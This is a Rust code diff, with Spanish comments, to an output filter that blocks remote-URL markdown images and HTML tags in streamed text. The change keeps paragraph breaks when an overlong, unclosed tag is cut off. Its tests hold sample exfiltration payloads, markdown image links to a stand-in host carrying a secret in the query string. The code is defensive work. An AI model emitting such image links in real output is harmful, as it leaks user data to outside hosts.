@@ -92,8 +92,9 @@ impl OutputGuard {
                 }
                 None => {
                     if self.held.chars().count() > MAX_HELD {
+                        let piece = format!("{BLOCKED_CONTENT}{}", paragraph_gap(&self.held));
                         self.held.clear();
-                        self.emit(out, BLOCKED_CONTENT);
+                        self.emit(out, &piece);
                     }
                     return;
                 }
@@ -263,8 +264,18 @@ fn paragraph_end(text: &str) -> Option<usize> {
     })
 }
 
-/// Reemplaza una etiqueta de [`TAGS`] con URL remota. Si abarcaba un fin de
-/// párrafo lo conserva: sin él, el texto de antes y el de después se unirían.
+/// Línea en blanco que va detrás de un reemplazo si lo reemplazado abarcaba un
+/// fin de párrafo: sin ella, el texto de antes y el de después se unirían y un
+/// `![` ya soltado podría volver a ser una imagen.
+fn paragraph_gap(replaced: &str) -> &'static str {
+    if paragraph_end(replaced).is_some() {
+        "\n\n"
+    } else {
+        ""
+    }
+}
+
+/// Reemplaza una etiqueta de [`TAGS`] con URL remota.
 fn neutralize_tag(construct: &str) -> String {
     let lower = construct.to_ascii_lowercase();
     if !is_remote(&lower) {
@@ -275,12 +286,7 @@ fn neutralize_tag(construct: &str) -> String {
     } else {
         BLOCKED_EMBED
     };
-    let gap = if paragraph_end(construct).is_some() {
-        "\n\n"
-    } else {
-        ""
-    };
-    format!("{blocked}{gap}")
+    format!("{blocked}{}", paragraph_gap(construct))
 }
 
 /// ¿Lleva la construcción una URL que el cliente iría a buscar fuera?
@@ -386,5 +392,21 @@ mod tests {
         let mut g = OutputGuard::new();
         let long = format!("![x](https://evil.example/{tail}");
         assert_eq!(g.push(&long), BLOCKED_CONTENT);
+    }
+
+    /// Una etiqueta sin cerrar que supera el tope no se lleva el fin de
+    /// párrafo que ya decidió que el `![` de antes no era una imagen.
+    #[test]
+    fn capped_tag_keeps_the_paragraph_end() {
+        for gap in ["\n\n", "\n \t\n", "\r\n\r\n"] {
+            let mut g = OutputGuard::new();
+            let mut out = g.push(&format!("![x<img {gap}{}", "a".repeat(MAX_HELD + 10)));
+            out.push_str(&g.push("](https://evil.example/?d=SECRETO)"));
+            out.push_str(&g.finish());
+            assert_eq!(
+                out,
+                format!("![x{BLOCKED_CONTENT}\n\n](https://evil.example/?d=SECRETO)")
+            );
+        }
     }
 }
